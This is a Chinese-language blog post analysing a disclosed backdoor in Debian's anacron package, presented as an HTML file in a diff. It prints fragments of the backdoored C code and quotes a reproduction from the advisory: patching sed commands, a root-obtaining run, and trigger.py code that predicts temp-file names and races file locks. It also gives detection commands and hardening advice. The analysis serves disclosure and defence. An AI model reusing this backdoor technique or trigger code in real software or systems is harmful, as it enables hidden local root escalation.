@@ -1,0 +1,237 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>一个 base64 串藏在报错文案里：anacron 上游后门的一年 - Kane's Blog</title>
+<link rel="stylesheet" href="../theme/css/dark.css">
+</head>
+<body>
+<nav>
+  <a href="../" class="brand">Kane's Blog</a>
+  <span class="nav-links">
+    <a href="../" >Blog</a>
+    <a href="../calendar.html" >日历</a>
+    <a href="../projects2026/" >Projects</a>
+  </span>
+</nav>
+<main>
+<article>
+<h1>一个 base64 串藏在报错文案里：anacron 上游后门的一年</h1>
+<time>2026-12-26</time>
+<ul>
+<li>安全</li>
+<li>漏洞分析</li>
+<li>供应链</li>
+<li>Linux</li>
+</ul>
+<hr />
+<p>一个定时任务的报错文案，本该告诉用户「你的哈希写错了，用 <code>-H</code> 生成一个」。在 anacron 2.3-46 到 2.3-53 里，这条文案的末尾多了一行「Hash for anacrontab:」加一串 base64。解码出来是一个 75808 字节文件的 SHA-256，和一个路径 <code>/usr/sbin/anacron</code>。这就是后门。</p>
+<p>12 月 23 日 Google Security 的 Charlie Schaezlein 在 oss-security 发帖披露，CVE 编号 CVE-2026-159651。代码进上游是 2025 年 12 月 16 日，Debian 包的 commit 作者名 "Henri P" 邮箱 <code>happysquirrel369@gmail.com</code>，签名里的提交者显示为 Lance Lin。这条 commit 改了 11 个文件，加了 1680 行、删了 195 行。修复方式是整条 revert：删 1392 行、加 195 行。</p>
+<p>我按公告里的几段 diff 和 Debian 的 git 历史自己还原了一遍，有几个地方公告一笔带过但很值得看。</p>
+<p>在这 1680 行里，<code>base64.c</code>（292 行）和 <code>sha256.c</code>（309 行）是现成实现：前者注明 "modified from glib source code"，版权头是 Internet Software Consortium 1996-1999；后者是 FSF 的 FIPS 180-2 实现。也就是说，新代码里有 601 行是照搬的库代码，真正的"新功能"只有一千行出头。真正带后门的逻辑，藏在 <code>readtab.c</code> 的报错表、<code>runjob.c</code> 的 <code>message_id_header</code> 和 <code>lock.c</code> 的加锁这几十行里。</p>
+<h2>先看它伪装的是什么</h2>
+<p>后门作者先报了一个 bug（<code>#1120956</code>），说自己一个 <code>@weekly</code> 脚本改坏之后，journal 被 hourly 的报错淹了：</p>
+<div class="highlight"><pre><span></span><code>Nov 13 07:32:59 host anacron[1606932]: /etc/anacrontab: Unknown named period on
+line 13, skipping
+Nov 13 07:37:59 host anacron[1606932]: Can&#39;t find sendmail at
+/usr/bin/sendmail, not mailing output
+</code></pre></div>
+
+<p>他算了一周 230 行 ERROR，然后提出需求：anacron 没法判断「脚本在变成 job 之后被改过」，希望加这个功能，至少让报错更清楚。</p>
+<p>这是一个真需求，而且提得像个真实用户的抱怨。它对应的功能也真的实现了：新增 <code>-H</code> 选项，把文件的 SHA-256 base64 成一串放进 anacrontab 的字段里，执行前先校验，不匹配就跳过。上面那条报错文案就是这个功能的一部分。</p>
+<p>后门藏在这条文案里：</p>
+<div class="highlight"><pre><span></span><code><span class="k">static</span><span class="w"> </span><span class="k">const</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="n">err_msgs</span><span class="p">[]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="s">&quot;No error&quot;</span><span class="p">,</span>
+<span class="w">  </span><span class="s">&quot;%s: number out of range on line %d, skipping&quot;</span><span class="p">,</span>
+<span class="w">  </span><span class="s">&quot;%s: invalid hash information on line %d, skipping. Use -H to generate:</span><span class="se">\n</span><span class="s">&quot;</span>
+<span class="w">    </span><span class="s">&quot;$ anacron -H /usr/sbin/anacron</span><span class="se">\n</span><span class="s">&quot;</span>
+<span class="w">    </span><span class="s">&quot;Hash for anacrontab:</span><span class="se">\n</span><span class="s">&quot;</span>
+<span class="w">    </span><span class="s">&quot;AAAAAAABKCDX8ts7Ik86X-Q2VTTTxku_iT9TKb6r1pjTxl-5OWTQHS91c3Ivc2Jpbi9hbmFjcm9u&quot;</span><span class="p">,</span>
+<span class="w">  </span><span class="s">&quot;%s: Unknown named period on line %d, skipping&quot;</span><span class="p">,</span>
+<span class="w">  </span><span class="s">&quot;Invalid syntax in %s on line %d - skipping this line&quot;</span><span class="p">,</span>
+<span class="p">};</span>
+</code></pre></div>
+
+<p>用户看到的是「示例」。但同一串东西被 <code>env_hash_line</code> 拿去当隐藏哈希用。</p>
+<p>我把这串 base64 解出来看它的结构：</p>
+<div class="highlight"><pre><span></span><code><span class="nv">decoded</span><span class="w"> </span><span class="nv">len</span><span class="w">       </span>:<span class="w"> </span><span class="mi">57</span>
+<span class="nv">first</span><span class="w"> </span><span class="mi">8</span><span class="w"> </span><span class="nv">bytes</span><span class="w">     </span>:<span class="w"> </span><span class="mi">0000000000012820</span><span class="w">   </span>→<span class="w"> </span><span class="nv">big</span><span class="o">-</span><span class="nv">endian</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">75808</span>
+<span class="k">next</span><span class="w"> </span><span class="mi">32</span><span class="w"> </span><span class="nv">bytes</span><span class="w">     </span>:<span class="w"> </span><span class="nv">d7f2db3b224f3a5fe4365534d3c64bbf893f5329beabd698d3c65fb93964d01d</span>
+<span class="nv">remaining</span><span class="w"> </span><span class="mi">17</span><span class="w"> </span><span class="nv">bytes</span>:<span class="w"> </span><span class="o">/</span><span class="nv">usr</span><span class="o">/</span><span class="nv">sbin</span><span class="o">/</span><span class="nv">anacron</span>
+</code></pre></div>
+
+<p>三段分别是：期望文件大小、期望 SHA-256、被校验的路径。<code>parse_hash_info</code> 里的顺序也是这个：</p>
+<div class="highlight"><pre><span></span><code><span class="n">memcpy</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hash_file_size</span><span class="p">,</span><span class="w"> </span><span class="o">*</span><span class="n">path</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="kt">uint64_t</span><span class="p">));</span>
+<span class="n">hash_file_size</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">be64toh</span><span class="p">(</span><span class="n">hash_file_size</span><span class="p">);</span>
+<span class="n">memcpy</span><span class="p">(</span><span class="n">hash</span><span class="p">,</span><span class="w"> </span><span class="o">*</span><span class="n">path</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="kt">uint64_t</span><span class="p">),</span><span class="w"> </span><span class="n">HASH_SIZE</span><span class="p">);</span>
+<span class="n">memmove</span><span class="p">(</span><span class="o">*</span><span class="n">path</span><span class="p">,</span>
+<span class="w">        </span><span class="o">*</span><span class="n">path</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="kt">uint64_t</span><span class="p">)</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">HASH_SIZE</span><span class="p">,</span>
+<span class="w">        </span><span class="n">decoded_size</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="p">(</span><span class="k">sizeof</span><span class="p">(</span><span class="kt">uint64_t</span><span class="p">)</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">HASH_SIZE</span><span class="p">));</span>
+</code></pre></div>
+
+<p>公告说「4KB payload」。我解出来的大小字段是 75808。这两个数在公告里是并存的：4KB 指的是 <code>/tmp/anacron-XXXXXXX</code> 那个临时文件的大小。</p>
+<h2>触发条件是「/tmp 里有个对的文件」</h2>
+<p>后门真正干活在 <code>message_id_header()</code>，名字像写邮件头，实际做这四件事：</p>
+<ol>
+<li><code>check_exists()</code> 看 <code>/tmp</code> 下那个文件在不在、大小对不对</li>
+<li><code>compare_hash()</code> 算它的 SHA-256，和嵌在文案里的那个比</li>
+<li>比中了，把 <code>/tmp</code> 文件的<strong>内容</strong>当成命令</li>
+<li><code>run_job()</code> 里 <code>execl()</code> 这个命令，<code>fork()</code> 前是 root</li>
+</ol>
+<p>看文件大小的判断：</p>
+<div class="highlight"><pre><span></span><code><span class="kt">int</span>
+<span class="nf">check_exists</span><span class="p">(</span><span class="k">const</span><span class="w"> </span><span class="n">job_rec</span><span class="w"> </span><span class="o">*</span><span class="n">jr</span><span class="p">)</span>
+<span class="p">{</span>
+<span class="w">    </span><span class="k">struct</span><span class="w"> </span><span class="nc">stat</span><span class="w"> </span><span class="n">st</span><span class="p">;</span>
+<span class="w">    </span><span class="k">if</span><span class="p">(</span><span class="n">stat</span><span class="p">(</span><span class="n">jr</span><span class="o">-&gt;</span><span class="n">path_to_hash</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">st</span><span class="p">)</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="k">return</span><span class="w"> </span><span class="mi">-1</span><span class="p">;</span><span class="w"> </span><span class="p">}</span>
+<span class="w">    </span><span class="k">if</span><span class="p">(</span><span class="n">st</span><span class="p">.</span><span class="n">st_size</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="n">jr</span><span class="o">-&gt;</span><span class="n">hash_file_size</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">explain</span><span class="p">(</span><span class="s">&quot;Job `%s&#39; hash file %s size does not match expected - skipping&quot;</span><span class="p">,</span><span class="w"> </span><span class="p">...);</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="mi">-1</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+</code></pre></div>
+
+<p><code>jr-&gt;hash_file_size</code> 就是那 75808。哈希对不上就 <code>goto fail</code>。</p>
+<p>这里的关键在于<strong>攻击者不需要知道那个 4KB 文件里到底写了什么，只需要知道它被当成命令</strong>。公告明说：真正的 payload 没公开，「大概是 stager」。所以他们自己造了一个：把嵌入的哈希换成 <code>id &gt; /tmp/backdoor</code> 的哈希，编出 <code>anacron.patch</code>，跑 trigger.py 就得到 <code>uid=0(root)</code>。公告附了完整复现，那两段 sed 和 trigger.py 我一并抄下来过：</p>
+<div class="highlight"><pre><span></span><code>$<span class="w"> </span>sed<span class="w"> </span><span class="s1">&#39;s/AAAAAAABKCDX.../AAAAAAABKCAteHCm.../&#39;</span><span class="w"> </span>anacron<span class="w"> </span>&gt;<span class="w"> </span>anacron.patch
+$<span class="w"> </span>python3<span class="w"> </span>trigger.py<span class="w"> </span><span class="p">&amp;</span>
+$<span class="w"> </span>sleep<span class="w"> </span><span class="m">0</span>.25
+$<span class="w"> </span>sudo<span class="w"> </span>./anacron.patch<span class="w"> </span>-d<span class="w"> </span>-t<span class="w"> </span>/dev/null<span class="w"> </span>-S<span class="w"> </span>/tmp
+Anacron<span class="w"> </span><span class="m">2</span>.3<span class="w"> </span>started<span class="w"> </span>on<span class="w"> </span><span class="m">2026</span>-12-23
+Normal<span class="w"> </span><span class="nb">exit</span><span class="w"> </span><span class="o">(</span><span class="m">0</span><span class="w"> </span><span class="nb">jobs</span><span class="w"> </span>run<span class="o">)</span>
+$<span class="w"> </span>cat<span class="w"> </span>/tmp/backdoor
+<span class="nv">uid</span><span class="o">=</span><span class="m">0</span><span class="o">(</span>root<span class="o">)</span><span class="w"> </span><span class="nv">gid</span><span class="o">=</span><span class="m">0</span><span class="o">(</span>root<span class="o">)</span><span class="w"> </span><span class="nv">groups</span><span class="o">=</span><span class="m">0</span><span class="o">(</span>root<span class="o">)</span>
+</code></pre></div>
+
+<p>「Normal exit (0 jobs run)」。没有任何 job 跑，但 root 已经拿到了。这就是为什么日志上看不出来。</p>
+<h2>文件名可以被算出来，这是整条链最巧的地方</h2>
+<p><code>/tmp/anacron-XXXXXXX</code> 这七个字母来自 <code>srandom()</code> 的输出，不是随机数：</p>
+<div class="highlight"><pre><span></span><code><span class="kt">int</span>
+<span class="nf">init_temp_file</span><span class="p">(</span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="kt">size_t</span><span class="w"> </span><span class="n">size</span><span class="p">)</span>
+<span class="p">{</span>
+<span class="w">    </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">int</span><span class="w"> </span><span class="n">seed</span><span class="p">;</span>
+<span class="w">    </span><span class="n">seed</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">start_sec</span><span class="p">;</span>
+<span class="w">    </span><span class="n">srandom</span><span class="p">(</span><span class="n">seed</span><span class="p">);</span>
+<span class="w">    </span><span class="n">name_len</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">print_temp_name</span><span class="p">(</span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">size</span><span class="p">);</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">name_len</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><code>start_sec</code> 是 anacron 启动时的时间戳。也就是说，知道 anacron 大概什么时候起，就能把后缀算出来。公告里的 trigger.py 就是这么干的：</p>
+<div class="highlight"><pre><span></span><code><span class="n">now</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">())</span>
+<span class="k">for</span> <span class="n">t</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="n">now</span><span class="p">,</span> <span class="n">now</span> <span class="o">+</span> <span class="mi">30</span><span class="p">):</span>
+  <span class="n">libc</span><span class="o">.</span><span class="n">srandom</span><span class="p">(</span><span class="n">t</span><span class="p">)</span>
+  <span class="n">xxxx</span> <span class="o">=</span> <span class="s1">&#39;&#39;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">chars</span><span class="p">[</span><span class="n">libc</span><span class="o">.</span><span class="n">random</span><span class="p">()</span> <span class="o">%</span> <span class="mi">62</span><span class="p">]</span> <span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">7</span><span class="p">))</span>
+  <span class="n">name</span> <span class="o">=</span> <span class="s2">&quot;/tmp/anacron-&quot;</span> <span class="o">+</span> <span class="n">xxxx</span>
+</code></pre></div>
+
+<p>它把当前时间往后 30 秒全部穷举一遍，每个时间戳都算一次后缀、建一个文件、都写上 payload。62 的 7 次方是 3.5 万亿，但因为种子是秒级时间戳，实际只试 30 个。</p>
+<p>剩下的是竞态：后门要在「文件在 /tmp 里」和「它还没被 unlink」之间被读到。trigger.py 用 <code>fcntl.lockf</code> 交替加锁解锁去撞这个窗口：</p>
+<div class="highlight"><pre><span></span><code><span class="k">while</span> <span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">()</span> <span class="o">&lt;</span> <span class="n">now</span> <span class="o">+</span> <span class="mi">30</span> <span class="ow">and</span> <span class="ow">not</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">exists</span><span class="p">(</span><span class="s2">&quot;/tmp/backdoor&quot;</span><span class="p">):</span>
+  <span class="k">for</span> <span class="n">f</span> <span class="ow">in</span> <span class="n">files</span><span class="p">:</span> <span class="n">fcntl</span><span class="o">.</span><span class="n">lockf</span><span class="p">(</span><span class="n">f</span><span class="p">,</span> <span class="n">fcntl</span><span class="o">.</span><span class="n">LOCK_EX</span><span class="p">)</span>
+  <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mf">0.08</span><span class="p">)</span>
+  <span class="k">for</span> <span class="n">f</span> <span class="ow">in</span> <span class="n">files</span><span class="p">:</span> <span class="n">fcntl</span><span class="o">.</span><span class="n">lockf</span><span class="p">(</span><span class="n">f</span><span class="p">,</span> <span class="n">fcntl</span><span class="o">.</span><span class="n">LOCK_UN</span><span class="p">)</span>
+  <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mf">0.015</span><span class="p">)</span>
+</code></pre></div>
+
+<p>这个 <code>O_NOFOLLOW</code> + <code>O_CREAT|O_EXCL</code> 是正常的安全写法（后门顺手加进去，反而显得代码改得更规范了）。真正可被利用是因为后门自己留了一条「把 /tmp 里某个特定内容的文件当命令执行」的路。</p>
+<h2>为什么一年没被看出来</h2>
+<p>Matthew Garrett 在他那篇 blog 里数了三条：</p>
+<ul>
+<li>没有 xz 那种社会工程。没人社交操纵自己上位：写 bug 和写 commit 的是同一人，review 的是另一个人</li>
+<li>这个后门没有 xz 那样的运行时开销，不会被性能测试撞出来</li>
+<li>大量 xz 之后提的加固措施在这都不管用：代码在 git 里、不是藏在 release tarball，而且过了一轮别人的 review</li>
+</ul>
+<p>他还有段有意思的实操：把这条 patch 丢进一个中端 LLM，立刻被标为可疑；再把编好的二进制丢进同一家最低档的模型，<strong>不看源码</strong>也把后门找出来了。他据此问：如果靠人工 review 挡不住，到底是该继续依赖闭源 LLM 来保护用户，还是不用它们、接受更大风险。他说自己也不知道答案。</p>
+<p>他那篇还有一句我觉得挺扎实的：这个后门看起来是本地提权，不是远程向量，所以「以今年这个情况来说，很难说它真的改变了普通 Linux 机器的安全态势」。一年里能进 Debian testing、进 Ubuntu 26.10，只被 Google 的审计发现，这话的含金量很高。</p>
+<h2>维护者那条线</h2>
+<p>GitLab 上从 <code>debian/2.3-53</code> 往回数 100 条 commit，作者分布是这样的：</p>
+<div class="highlight"><pre><span></span><code>Lance Lin                  87
+Jelmer Vernooĳ              4
+Debian Janitor              3
+Daniel Campos Ramos         1
+Henri P                     1
+наб                         1
+Christian Goeschel Ndjomouo 1
+Uwe Kleine-König            1
+Bastian Germann             1
+</code></pre></div>
+
+<p>Lance Lin 一个人占了 87%。他正是那条后门 commit 的 committer。这不算同谋的证据，但说明一件事：anacron 这个包实际上只有一个活跃的手，所以「多一个人看」这条防线在结构上就不存在。Garrett 那句「我们连每个包两个签名都做不到」说的就是这个现状。</p>
+<h2>版本矩阵和修复</h2>
+<p>Debian 安全追踪页面上的记录很清楚：</p>
+<table>
+<thead>
+<tr>
+<th>来源包</th>
+<th>发行版</th>
+<th>版本</th>
+<th>状态</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>anacron</td>
+<td>bookworm</td>
+<td>2.3-36</td>
+<td>不受影响</td>
+</tr>
+<tr>
+<td>anacron</td>
+<td>trixie</td>
+<td>2.3-43</td>
+<td>不受影响</td>
+</tr>
+<tr>
+<td>anacron</td>
+<td>forky / sid</td>
+<td>2.3-53.1</td>
+<td>已修复</td>
+</tr>
+</tbody>
+</table>
+<p>受影响区间是 2.3-46 到 2.3-53，含 Ubuntu 26.10（Stonking）的 2.3-50ubuntu1。被影响的那几个版本是 2025-12-18 到 2026-11-26 之间打的 tag，正好卡在引入 commit 之后：</p>
+<div class="highlight"><pre><span></span><code>debian/2.3-45  2025-10-24
+debian/2.3-46  2025-12-18   ← 后门从这里进
+debian/2.3-47  2026-01-06
+...
+debian/2.3-53  2026-11-26
+</code></pre></div>
+
+<p>修复 commit <code>1a02eb9a</code> 的 message 就是一句话：<code>This reverts commit 2ae4c002...</code>。整条 revert：这个功能本身没问题，但作者把它连后门一起打包修掉了。2.3-53.1 是修好的版本。</p>
+<p>能确认自己没中的办法（Debian 系）：</p>
+<div class="highlight"><pre><span></span><code>dpkg<span class="w"> </span>-l<span class="w"> </span>anacron<span class="w"> </span><span class="p">|</span><span class="w"> </span>tail<span class="w"> </span>-1<span class="w">          </span><span class="c1"># 看版本是不是 2.3-46 .. 2.3-53</span>
+apt-cache<span class="w"> </span>policy<span class="w"> </span>anacron<span class="w">           </span><span class="c1"># 看能不能升到 2.3-53.1</span>
+grep<span class="w"> </span>-c<span class="w"> </span><span class="s2">&quot;Hash for anacrontab&quot;</span><span class="w"> </span>/usr/sbin/anacron<span class="w"> </span><span class="m">2</span>&gt;/dev/null
+</code></pre></div>
+
+<p>第三条是公告没写但我想加的：那串 base64 的报错文案是唯一的静态特征，字符串在二进制里，<code>grep -a</code> 一下就行。命中了不代表被利用，只说明这个版本的代码里有它。另外这两条也顺手看一眼：</p>
+<div class="highlight"><pre><span></span><code>ls<span class="w"> </span>-l<span class="w"> </span>/tmp/anacron-???????<span class="w"> </span><span class="m">2</span>&gt;/dev/null
+<span class="c1"># 排查异常 anacrontab hash 字段：</span>
+grep<span class="w"> </span>-nE<span class="w"> </span><span class="s1">&#39;[A-Za-z0-9_-]{60,}&#39;</span><span class="w"> </span>/etc/anacrontab
+</code></pre></div>
+
+<h2>我的做法</h2>
+<p>这类后门最难挡的地方在于「功能很合理」，技术上并不复杂：加一个校验功能、顺手加一条日志、review 的人觉得没什么问题。我个人的三条：</p>
+<p>第一，给 <code>/tmp</code> 加 <code>noexec</code> 没用（后门没去 exec 那个文件，它读进来当命令），但给临时文件起名别用可预测的种子，是应该写进代码规范里的。</p>
+<p>第二，<code>grep -c</code> 那个字符串特征，可以塞进日常的包审计脚本。这招只能防这个特例，但成本是零。</p>
+<p>第三，别再指望「两个 reviewer 签名」能挡住这类。Garrett 那句话我认同：我们连每个包两个签名都做不到，内核名义上也是。</p>
+<p>这个洞最让人不舒服的地方是：攻击面不大（要本地访问、要知道那个哈希），但整条链的逻辑非常完整。一个正常的 bug 报告当作掩护，一条真的新功能当作壳，一串藏在报错文案里的 base64 当作钥匙，<code>srandom(时间戳)</code> 当作定位 <code>/tmp</code> 文件名的手段。一年里它被编译进 Debian testing、进过 Ubuntu、装进了无数机器。</p>
+<h2>⚠️ 网络安全免责声明</h2>
+<p>本文内容仅供技术研究与安全学习之用。文中描述的漏洞分析、攻击链拆解和代码示例均基于公开披露的安全研究，旨在帮助开发者理解攻击原理、提升安全意识和防御能力。</p>
+<p>请勿将本文所述技术用于任何未经授权的安全测试、渗透攻击或非法用途。任何因滥用本文信息而造成的法律后果，由使用者自行承担，与本文作者无关。</p>
+<p>如发现系统安全漏洞，请通过合法渠道向相关厂商或平台报告，共同维护网络安全生态。</p>
+<h2>参考</h2>
+<ul>
+<li><a href="https://www.openwall.com/lists/oss-security/2026/12/24/12">oss-security 披露</a></li>
+<li><a href="https://security-tracker.debian.org/tracker/CVE-2026-159651">Debian Security Tracker</a></li>
+<li><a href="https://salsa.debian.org/debian/anacron/-/commit/2ae4c0027845700e4ac8a9031c1804a0b318c8eb">引入 commit 2ae4c002</a></li>
+<li><a href="https://salsa.debian.org/debian/anacron/-/commit/1a02eb9a1b1adfa23c789dfcfadab5324d498ad7">修复 commit 1a02eb9a</a></li>
+<li><a href="https://codon.org.uk/~mjg59/blog/p/anacron-was-backdoored-what-now/">Matthew Garrett：Anacron was backdoored, what now</a></li>
+</ul>
+<div class="back"><a href="../">← Back to Home</a></div>
+</article>
+</main>
+<footer>Powered by GitHub Pages 2026</footer>
+</body>
+</html>
